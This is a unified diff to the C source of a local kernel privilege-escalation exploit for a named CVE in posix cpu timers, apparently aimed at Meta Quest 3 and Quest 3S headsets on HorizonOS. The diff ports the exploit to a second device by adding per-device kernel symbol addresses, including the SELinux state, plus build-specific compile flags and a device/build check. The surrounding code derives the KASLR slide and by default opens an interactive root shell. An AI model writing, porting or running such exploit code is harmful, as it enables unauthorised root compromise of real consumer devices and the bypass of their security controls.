@@ -2,7 +2,7 @@
  * SPDX-License-Identifier: MIT
  *
  * CVE-2026-98260 - posix cpu timers: unprivileged uid-0 shell
- * Port target : Meta Quest 3 (eureka), HorizonOS 2.10.0
+ * Port targets: Meta Quest 3 (eureka) and Quest 3S (panther), HorizonOS 2.10.0
  *               kernel 5.10.252-g6deb404545b9, Android 14, 6 CPUs
  *
  * The bug is the 5.10 begin_new_exec() ordering: after de_thread() the exec
@@ -53,7 +53,9 @@
  *
  * Build (API 34; API 21 fails TLS alignment for -static):
  *   aarch64-linux-android34-clang -static -O2 -Wall -pthread \
- *       -o timer timer_clean.c
+ *       -DTARGET_EUREKA  -o timer-eureka  timer_clean.c
+ *   aarch64-linux-android34-clang -static -O2 -Wall -pthread \
+ *       -DTARGET_PANTHER -o timer-panther timer_clean.c
  *
  * On any unverified state the process parks without reaping.  A failed
  * plant leaves a zombie behind; never reap it after the timer was armed.
@@ -83,6 +85,35 @@
 #include <sys/stat.h>
 #include <sys/types.h>
 
+/*
+ * One source, two device builds.  The primitive and every struct layout are
+ * shared; only the three image addresses move between eureka (Quest 3) and
+ * panther (Quest 3S) on HorizonOS 2.10.  Addresses below were read from each
+ * device's own vmlinux with llvm-nm:
+ *
+ *   eureka  do_timer_create 0xffffffc0082bc7cc + 0x94 = 0xffffffc0082bc860
+ *   panther do_timer_create 0xffffffc0082bc69c + 0x94 = 0xffffffc0082bc730
+ *
+ * Build with -DTARGET_EUREKA or -DTARGET_PANTHER.  The default stays eureka
+ * so existing build lines keep producing the verified Quest 3 binary.
+ */
+#if !defined(TARGET_EUREKA) && !defined(TARGET_PANTHER)
+#define TARGET_EUREKA 1
+#endif
+#if defined(TARGET_EUREKA) && defined(TARGET_PANTHER)
+#error "build one target at a time: TARGET_EUREKA or TARGET_PANTHER"
+#endif
+
+#if defined(TARGET_PANTHER)
+#define TARGET_NAME  "panther"
+#define TARGET_LABEL "Quest 3S"
+#define TARGET_BUILD "4183210015200610"
+#else
+#define TARGET_NAME  "eureka"
+#define TARGET_LABEL "Quest 3"
+#define TARGET_BUILD "53145330026600520"
+#endif
+
 #define TR "/sys/kernel/tracing"
 #define CPU_TRIG 2
 #define NTIMERS 4096
@@ -105,7 +136,7 @@
 #define CRED_UID_OFF 8ULL
 
 /*
- * Link-time (pre-KASLR) addresses for this exact image
+ * Link-time (pre-KASLR) addresses, selected per device below
  * (kernel 5.10.252-g6deb404545b9 from build 53145330026600520).
  *
  * LINK_TIMER_SITE is do_timer_create+0x94, the kzalloc() of struct k_itimer
@@ -113,8 +144,16 @@
  * and a 2 MB aligned KASLR slide preserves its low 21 bits.  Subtracting the
  * link-time address therefore recovers the slide for the current boot.
  */
+#if defined(TARGET_PANTHER)
+#define LINK_TIMER_SITE    0xffffffc0082bc730ULL
+#else
 #define LINK_TIMER_SITE    0xffffffc0082bc860ULL
+#endif
+#if defined(TARGET_PANTHER)
+#define LINK_SELINUX_STATE 0xffffffc00a9431d8ULL /* struct selinux_state, .bss */
+#else
 #define LINK_SELINUX_STATE 0xffffffc00a9531d8ULL /* struct selinux_state, .bss */
+#endif
 
 /*
  * Harmless, observable image-data symbol used only to prove that the derived
@@ -123,7 +162,11 @@
  * It lives in .data, is writable by its sysctl handler, and zeroing it (plus
  * the adjacent perf_event_mlock int) cannot damage the kernel.
  */
+#if defined(TARGET_PANTHER)
+#define LINK_PERF_PARANOID 0xffffffc00a6ea208ULL
+#else
 #define LINK_PERF_PARANOID 0xffffffc00a6fa208ULL
+#endif
 
 /* KASLR sanity window for arm64 VA_BITS=39: offset = 2^36 + (seed & mask). */
 #define KASLR_MIN 0x1000000000ULL
@@ -157,6 +200,10 @@ static int g_cpu = CPU_TRIG;
 static unsigned long long g_base;
 static unsigned long long g_timer_site;
 static unsigned long long g_slide;
+/* Set only when ro.build.version.incremental matches the build whose image
+ * addresses this binary carries.  A different build is refused before the
+ * exploit starts: its slab geometry is not calibrated either. */
+static int g_build_verified;
 static unsigned g_timer_low21;
 static unsigned g_cred_low21;
 static int g_held;
@@ -1306,6 +1353,8 @@ static unsigned long long derive_slide(void)
 {
     unsigned long long s;
 
+    if (!g_build_verified)
+        return 0;
     if (!g_timer_site || g_timer_site < LINK_TIMER_SITE)
         return 0;
     s = g_timer_site - LINK_TIMER_SITE;
@@ -1815,6 +1864,54 @@ static void dump_child_caps(const char *tag, pid_t pid)
     }
 }
 
+/*
+ * Refuse to run a Quest 3 payload on a Quest 3S, and vice versa.  The two
+ * devices share a kernel family but not symbol addresses; running the wrong
+ * binary would only reach a failed calibration at best.  A build mismatch is
+ * refused before tracefs: the image addresses, slab geometry and timer
+ * allocation site are calibrated for one incremental build.
+ */
+extern int __system_property_get(const char *name, char *value);
+
+static int target_gate(void)
+{
+    char dev[128] = {0};
+    char build[128] = {0};
+    int n;
+
+    if (__system_property_get("ro.product.device", dev) <= 0 || !dev[0]) {
+        logf("[-] TARGET_MISMATCH: cannot read ro.product.device; "
+             "refusing to run\n");
+        return -1;
+    }
+    if (strcmp(dev, TARGET_NAME)) {
+        logf("[-] TARGET_MISMATCH: device=%s payload=%s (%s); "
+             "use the %s payload\n",
+             dev, TARGET_NAME, TARGET_LABEL,
+             strcmp(dev, "eureka") ? (strcmp(dev, "panther") ? "matching" :
+                                      "Quest 3S (timer-panther)") :
+                                     "Quest 3 (timer-eureka)");
+        return -1;
+    }
+
+    n = __system_property_get("ro.build.version.incremental", build);
+    if (n <= 0 || !build[0]) {
+        logf("[-] BUILD_MISMATCH: cannot read ro.build.version.incremental "
+             "(expected %s); refusing to run\n", TARGET_BUILD);
+        return -2;
+    } else if (strcmp(build, TARGET_BUILD)) {
+        logf("[-] BUILD_MISMATCH: device=%s build=%s expected=%s; refusing "
+             "to run an exploit calibrated for another image\n",
+             dev, build, TARGET_BUILD);
+        return -2;
+    } else {
+        g_build_verified = 1;
+        logf("[+] target=%s (%s) build=%s verified=1\n",
+             TARGET_NAME, TARGET_LABEL, build);
+    }
+    return 0;
+}
+
 static int worker_main(int argc, char **argv)
 {
     unsigned char *raw;
@@ -1838,6 +1935,13 @@ static int worker_main(int argc, char **argv)
     if (argc > argi && !strcmp(argv[argi], "wait")) {
         int sm = 0;
         const char *cmd = NULL;
+        int gate;
+
+        /* The wait child is normally spawned by an already-gated parent, but
+         * a direct invocation must not skip the device/build check. */
+        gate = target_gate();
+        if (gate != 0)
+            return gate == -2 ? 5 : 4;
 
         if (argc > argi + 1) {
             if (!strcmp(argv[argi + 1], "shell") || !strcmp(argv[argi + 1], "sh"))
@@ -1896,6 +2000,13 @@ static int worker_main(int argc, char **argv)
     } else {
         /* Default: drop into an interactive root shell once uid 0 is reached. */
         shell_mode = 1;
+    }
+
+    {
+        int gate = target_gate();
+
+        if (gate != 0)
+            return gate == -2 ? 5 : 4;
     }
 
     /* Optional flag: use the rb_right branch so low capability bits survive. */
